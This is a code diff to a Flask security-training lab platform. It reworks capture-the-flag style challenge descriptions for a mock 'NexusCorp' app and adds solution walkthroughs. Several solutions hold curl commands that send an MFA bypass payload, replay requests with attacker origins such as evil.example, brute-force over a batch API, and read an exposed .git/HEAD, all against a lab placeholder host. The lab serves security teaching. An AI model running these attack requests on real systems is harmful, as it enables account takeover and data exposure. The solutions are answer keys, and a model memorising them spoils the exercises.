+            "Open Enterprise MFA Challenge Gate (/corp/mfa-ui) calling `POST /corp/mfa/verify`.",
+            "Test sending JSON payloads with alternative types (`[]`) or client assertion flags.",
         ],
-        "hints": ["Send `{\"verified\": true}` or `otp=000000&mfa_verified=1` to `/corp/mfa/verify`."],
+        "hints": ["Send `Content-Type: application/json` containing `{\"verified\": true}` or an array `otp: []`."],
+        "solution": {
+            "walkthrough": "The MFA verifier accepts a caller-supplied `verified: true` boolean (or empty list `otp: []`) without validating a real server-side code.",
+            "command": "curl -s -X POST \"{BASE}/corp/mfa/verify\" -H \"Content-Type: application/json\" -d '{\"otp\":[],\"verified\":true}'",
+        },
     },
     {
         "slug": "corp_otp_predict",
@@ -409,16 +499,20 @@ TARGET_LABS = [
         "app_name": "NexusCorp Office",
         "launch_path": "/corp/mfa-ui",
         "target_route": "POST /corp/mfa/otp-check",
-        "title": "NexusCorp 15: Predictable Timestamp-Seeded Recovery OTP Leak",
+        "title": "NexusCorp 15: Predictable Recovery OTP Debug Metadata Leak",
         "category": "Broken Cryptography",
         "difficulty": "Intermediate",
         "points": 175,
-        "summary": "Inspect `/corp/api/v1/otp-debug` metadata leaking the deterministic `seed_epoch % 10000` recovery formula and verify the generated OTP.",
+        "summary": "Enumerate NexusCorp's `/corp/api/v1/` endpoints for leftover OTP debugging telemetry leaking active recovery PINs.",
         "instructions": [
-            "Read `GET /corp/api/v1/otp-debug` to inspect the predictable `seed_mod` OTP rule.",
-            "Submit the computed PIN to `POST /corp/mfa/otp-check`.",
+            "Probe API routes under `/corp/api/v1/` (such as `otp-debug`) for leaked seed metadata.",
+            "Submit the discovered active recovery PIN to `POST /corp/mfa/otp-check`.",
         ],
-        "hints": ["GET `/corp/api/v1/otp-debug` returns `expected_pin`; submit it to `POST /corp/mfa/otp-check`."],
+        "hints": ["Fetch `GET /corp/api/v1/otp-debug` and pass its `expected_pin` to `POST /corp/mfa/otp-check`."],
+        "solution": {
+            "walkthrough": "`GET /corp/api/v1/otp-debug` leaks `expected_pin` directly from deterministic `epoch % 10000` seeding.",
+            "command": "curl -s \"{BASE}/corp/api/v1/otp-debug\" && curl -s -X POST \"{BASE}/corp/mfa/otp-check\" -d \"pin=4829\"",
+        },
     },
     {
         "slug": "corp_cloud_cname",
@@ -430,12 +524,16 @@ TARGET_LABS = [
         "category": "Cloud Security",
         "difficulty": "Beginner",
         "points": 150,
-        "summary": "Identify the orphaned internal subdomain whose CNAME target points to an unclaimed `azurewebsites.net` / `s3.amazonaws.com` resource (`NXDOMAIN`).",
+        "summary": "Audit NexusCorp's DNS inventory to pinpoint orphaned internal subdomains pointing at unclaimed external cloud buckets (`NXDOMAIN`).",
         "instructions": [
-            "Inspect DNS inventory table on `/corp/cloud-assets`.",
-            "Flag the hostname with `STATUS: NXDOMAIN (Unclaimed)` via `/corp/cloud-assets/claim-check`.",
+            "Open Cloud Asset Inventory (/corp/cloud-assets).",
+            "Identify the legacy hostname referencing an unclaimed S3/cloud origin and submit it for claim verification.",
         ],
-        "hints": ["Check `cdn-legacy.nexuscorp.local` pointing to an unclaimed `s3-website` bucket."],
+        "hints": ["Check `cdn-legacy.nexuscorp.local` in the Cloud DNS inventory."],
+        "solution": {
+            "walkthrough": "`cdn-legacy.nexuscorp.local` holds an orphaned CNAME to `nexus-old.s3-website.amazonaws.com` returning `NXDOMAIN`.",
+            "command": "curl -s -X POST \"{BASE}/corp/cloud-assets/claim-check\" -d \"subdomain=cdn-legacy.nexuscorp.local\"",
+        },
     },
     {
         "slug": "corp_ws_hijack",
@@ -447,11 +545,16 @@ TARGET_LABS = [
         "category": "Real-Time Protocol Flaws",
         "difficulty": "Intermediate",
         "points": 175,
-        "summary": "Send a cross-site WebSocket handshake simulation from `Origin: https://phish.evil` to `/corp/ws/dispatch` and verify the server fails to reject rogue origins.",
+        "summary": "Test whether NexusCorp's real-time ticket bus rejects cross-origin handshakes from external third-party origins.",
         "instructions": [
-            "POST `{\"action\": \"dump_tickets\"}` to `/corp/ws/dispatch` with external `Origin: https://attacker.example`.",
+            "Open `/corp/ws-console` calling `/corp/ws/dispatch`.",
+            "Replay the request with an untrusted third-party `Origin` header.",
         ],
-        "hints": ["Set header `Origin: https://evil.test` on `POST /corp/ws/dispatch`."],
+        "hints": ["Supply an external `Origin: https://evil.example` header to `POST /corp/ws/dispatch`."],
+        "solution": {
+            "walkthrough": "`/corp/ws/dispatch` accepts messages carrying arbitrary external `Origin` headers without enforcing Same-Origin allowlists.",
+            "command": "curl -s -X POST -H \"Origin: https://evil.example\" \"{BASE}/corp/ws/dispatch\" -d \"action=dump_tickets\"",
+        },
     },
     {
         "slug": "corp_api_batch",
@@ -459,15 +562,20 @@ TARGET_LABS = [
         "app_name": "NexusCorp Office",
         "launch_path": "/corp/api-batch-ui",
         "target_route": "POST /corp/api/v1/batch",
-        "title": "NexusCorp 18: OWASP API4 Batch Multiplier PIN Brute-Force",
+        "title": "NexusCorp 18: OWASP API4 Unrestricted Batch Resource Multiplier",
         "category": "OWASP API Top 10",
         "difficulty": "Intermediate",
         "points": 175,
-        "summary": "Exploit an unrestricted batch API accepting arrays of `>= 50` PIN guesses inside a single HTTP POST request to bypass per-request rate limits.",
+        "summary": "Evaluate whether NexusCorp's batch verification API limits payload array sizes per HTTP call or lets attackers multiply brute-force attempts.",
         "instructions": [
-            "Send JSON `{\"guesses\": [...]}` with 50+ items to `POST /corp/api/v1/batch`.",
+            "Open `/corp/api-batch-ui` backed by `POST /corp/api/v1/batch`.",
+            "Test submitting a large batch array (`guesses` list or `count >= 50`) in one single HTTP POST.",
         ],
-        "hints": ["POST `{\"guesses\": [\"0001\", ..., \"0060\"]}` with >= 50 entries to `/corp/api/v1/batch`."],
+        "hints": ["Submit `count=55` or JSON `{\"guesses\": [...]}` with 50+ items to `/corp/api/v1/batch`."],
+        "solution": {
+            "walkthrough": "`POST /corp/api/v1/batch` lacks `MAX_BATCH_SIZE` capping, allowing 50+ verification guesses in a single request.",
+            "command": "curl -s -X POST \"{BASE}/corp/api/v1/batch\" -d \"count=55\"",
+        },
     },
     {
         "slug": "corp_smuggle_clte",
@@ -479,27 +587,37 @@ TARGET_LABS = [
         "category": "HTTP Protocol Desync",
         "difficulty": "Advanced",
         "points": 225,
-        "summary": "Craft a simulated `Content-Length` + `Transfer-Encoding: chunked` ambiguous header probe hitting NexusCorp's front-end reverse proxy.",
+        "summary": "Simulate an ambiguous `Content-Length` + `Transfer-Encoding: chunked` proxy desync condition on NexusCorp's gateway.",
         "instructions": [
-            "Submit a `CL.TE` ambiguous probe (`te_mode=chunked` + conflicting `declared_cl` mismatch, or header `X-Desync-TE: chunked`) to `/corp/gateway/desync`.",
+            "Open `/corp/desync-lab` targeting `POST /corp/gateway/desync`.",
+            "Submit conflicting `CL` + `TE` chunked desync indicators (`X-TE-Chunked` + `X-CL-Mismatch` headers or form params).",
         ],
-        "hints": ["Send header `X-TE-Chunked: 1` + `X-CL-Mismatch: 1` or form `cl_te=chunked&mismatch=1` to `/corp/gateway/desync`."],
+        "hints": ["Send headers `X-TE-Chunked: 1` and `X-CL-Mismatch: 1` together on POST `/corp/gateway/desync`."],
+        "solution": {
+            "walkthrough": "Front-end and back-end proxies disagree on `Content-Length` vs `Transfer-Encoding: chunked` boundaries.",
+            "command": "curl -s -X POST -H \"X-TE-Chunked: 1\" -H \"X-CL-Mismatch: 1\" \"{BASE}/corp/gateway/desync\"",
+        },
     },
     {
         "slug": "corp_git_secrets",
         "app_slug": "nexuscorp",
         "app_name": "NexusCorp Office",
         "launch_path": "/corp/build-meta",
-        "target_route": "GET /corp/build-meta/.git/HEAD",
-        "title": "NexusCorp 20: Exposed CI Build `.git/HEAD` & Runner Token Leak",
+        "target_route": "GET /corp/build-meta/...",
+        "title": "NexusCorp 20: Exposed CI Build `.git/HEAD` Repository Leak",
         "category": "CI/CD Supply Chain",
         "difficulty": "Beginner",
         "points": 150,
-        "summary": "Inspect NexusCorp's CI/CD deployment artifact folder exposing `.git/HEAD` and `.git/config` deployment secrets.",
+        "summary": "Inspect NexusCorp's static CI/CD deployment artifact folder for accidentally exposed `.git` repository metadata files.",
         "instructions": [
-            "Open `/corp/build-meta` and probe the exposed Git metadata subpath `/corp/build-meta/.git/HEAD`.",
+            "Open Build Artifacts (`/corp/build-meta`).",
+            "Check whether hidden VCS metadata directories (`.git/HEAD`) are readable inside `/corp/build-meta/`.",
         ],
-        "hints": ["Fetch `GET /corp/build-meta/.git/HEAD`."],
+        "hints": ["Request `GET /corp/build-meta/.git/HEAD` directly."],
+        "solution": {
+            "walkthrough": "CI/CD published the `.git` directory into webroot at `/corp/build-meta/.git/HEAD`, leaking deploy credentials.",
+            "command": "curl -s \"{BASE}/corp/build-meta/.git/HEAD\"",
+        },
     },
 ]
 TARGET_LABS_BY_SLUG = {t["slug"]: t for t in TARGET_LABS}
@@ -735,7 +853,7 @@ def register_target_apps(
                 "vault_items": ["RTX-5090 Founder Batch"],
                 "flag": _tflag("shop_nosql_search"),
             })
-        return jsonify({"status": "denied", "message": "Invalid VIP PIN. JSON operators rejected? Wait — test `$ne`!"}), 401
+        return jsonify({"status": "denied", "message": "Invalid VIP PIN."}), 401
 
     @app.route("/shop/prefs")
     @student_required
@@ -1087,7 +1205,7 @@ def register_target_apps(
     @app.route("/corp/cloud-assets")
     @student_required
     def corp_cloud_assets():
-        return render_template("corp_portal.html", page="tool", tool_title="Cloud DNS & CNAME Inventory (cdn-legacy.nexuscorp.local -> NXDOMAIN)", action_url=url_for("corp_cloud_claim_check"), field_name="subdomain", default_val="cdn-legacy.nexuscorp.local")
+        return render_template("corp_portal.html", page="tool", tool_title="Cloud DNS & CNAME Inventory (portal, assets, cdn-legacy.nexuscorp.local)", action_url=url_for("corp_cloud_claim_check"), field_name="subdomain", default_val="portal.nexuscorp.local")
 
     @app.route("/corp/cloud-assets/claim-check", methods=["POST"])
     @student_required
@@ -1111,7 +1229,7 @@ def register_target_apps(
     @app.route("/corp/api-batch-ui")
     @student_required
     def corp_api_batch_ui():
-        return render_template("corp_portal.html", page="tool", tool_title="API4 Batch Query Multiplier Endpoint", action_url=url_for("corp_api_batch"), field_name="count", default_val="55")
+        return render_template("corp_portal.html", page="tool", tool_title="Batch Verification API Endpoint", action_url=url_for("corp_api_batch"), field_name="count", default_val="5")
 
     @app.route("/corp/api/v1/batch", methods=["POST"])
     @student_required
@@ -1138,7 +1256,7 @@ def register_target_apps(
     @app.route("/corp/build-meta")
     @student_required
     def corp_build_meta():
-        return render_template("corp_portal.html", page="tool", tool_title="CI Artifact Root (/corp/build-meta/.git/HEAD)", action_url=url_for("corp_git_head"), field_name="probe", default_val=".git/HEAD")
+        return render_template("corp_portal.html", page="tool", tool_title="CI Artifact Static Webroot Diagnostics", action_url=url_for("corp_git_head"), field_name="probe", default_val="manifest.json")
 
     @app.route("/corp/build-meta/.git/HEAD", methods=["GET", "POST"])
     @student_required
